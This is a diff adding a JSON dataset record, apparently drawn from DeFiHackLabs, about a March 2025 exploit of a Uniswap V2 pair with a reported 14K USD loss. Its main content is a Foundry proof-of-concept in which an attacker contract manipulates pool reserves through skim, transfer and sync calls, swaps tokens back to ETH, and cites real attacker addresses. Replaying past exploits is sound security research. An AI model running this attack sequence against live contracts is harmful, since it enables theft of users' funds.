@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250301_uni",
+  "slug": "uni_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "UNI",
+  "attack_date": "2025-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0x76ea342bc038d665e8a116392c82552d2605eda1",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 14K USD\n// Attacker : https://etherscan.io/address/0x97d8170e04771826a31c4c9b81e9f9191a1c8613\n// Attack Contract : https://etherscan.io/address/0x2901c8b8e6d9f2c9f848987ded74b776ab1f973e\n// Vulnerable Contract : https://etherscan.io/address/0x76ea342bc038d665e8a116392c82552d2605eda1\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0x6c8aed8d0eab29416cd335038cd5ee68c5e27bfb001c9eac7fc14c7075ed4420?line=0\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x76ea342bc038d665e8a116392c82552d2605eda1\n\n// @Analysis\n// Post-mortem : https://x.com/CertiKAlert/status/1897973904653607330\n// Twitter Guy : https://x.com/CertiKAlert/status/1897973904653607330\n// Hacking God : N/A\n\naddress constant SamPrisonman = 0xdDF309b8161aca09eA6bBF30Dd7cbD6c474FF700;\naddress constant UniswapV2Router02 = 0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D;\naddress constant UniswapV2Pair = 0x76EA342BC038d665e8a116392c82552D2605edA1;\naddress constant addr1 = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;\naddress constant addr2 = 0xaCa4263fFddA9E60C7260AAbA08c2b8F80D63cB1;\naddress constant attacker = 0x97d8170e04771826A31C4c9B81E9f9191a1C8613;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 21992033);\n        deal(attacker, 4e-15 ether);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", address(attacker).balance, 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC{value: 4e-15 ether}();\n        // deal(address(attC), 4e-15 ether);\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", address(attacker).balance, 18);\n    }\n}\n\ncontract AttackerC {\n    constructor() payable {\n        (bool s1, ) = addr2.call(abi.encodeWithSelector(bytes4(0x4f49cd31)));\n        s1;\n\n        address[] memory path = new address[](2);\n        path[0] = addr1;\n        path[1] = SamPrisonman;\n        (bool s2, ) = UniswapV2Router02.call{value: address(this).balance}(\n            abi.encodeWithSelector(\n                IUniswapV2Router02.swapExactETHForTokensSupportingFeeOnTransferTokens.selector,\n                0,\n                path,\n                address(this),\n                block.timestamp\n            )\n        );\n        s2;\n\n        (bool s3, ) = UniswapV2Pair.call(abi.encodeWithSelector(IUniswapV2PairLike.skim.selector, UniswapV2Pair));\n        s3;\n\n        (bool s4, ) = SamPrisonman.call(abi.encodeWithSelector(ISamPrisonman.transfer.selector, UniswapV2Pair, uint256(1)));\n        s4;\n\n        (bool s5, ) = UniswapV2Pair.call(abi.encodeWithSelector(IUniswapV2PairLike.sync.selector));\n        s5;\n\n        uint256 bal = 0;\n        (bool s6, bytes memory r6) = SamPrisonman.call(abi.encodeWithSelector(ISamPrisonman.balanceOf.selector, address(this)));\n        if (s6 && r6.length >= 32) {\n            bal = abi.decode(r6, (uint256));\n        }\n\n        (bool s7, ) = SamPrisonman.call(abi.encodeWithSelector(ISamPrisonman.approve.selector, UniswapV2Router02, type(uint256).max));\n        s7;\n\n        address[] memory path2 = new address[](2);\n        path2[0] = SamPrisonman;\n        path2[1] = addr1;\n        (bool s8, ) = UniswapV2Router02.call(\n            abi.encodeWithSelector(\n                IUniswapV2Router02.swapExactTokensForETHSupportingFeeOnTransferTokens.selector,\n                bal,\n                0,\n                path2,\n                tx.origin,\n                block.timestamp\n            )\n        );\n        s8;\n    }\n\n    receive() external payable {}\n}\n\ninterface ISamPrisonman {\n\tfunction approve(address, uint256) external returns (bool);\n\tfunction balanceOf(address) external returns (uint256);\n\tfunction transfer(address, uint256) external returns (bool); \n}\ninterface IUniswapV2Router02 {\n\tfunction swapExactTokensForETHSupportingFeeOnTransferTokens(uint256, uint256, address[] calldata, address, uint256) external;\n\tfunction swapExactETHForTokensSupportingFeeOnTransferTokens(uint256, address[] calldata, address, uint256) external payable; \n}\ninterface IUniswapV2PairLike {\n    function skim(address to) external;\n    function sync() external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-03/UNI_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/CertiKAlert/status/1897973904653607330"
+    ]
+  }
+}
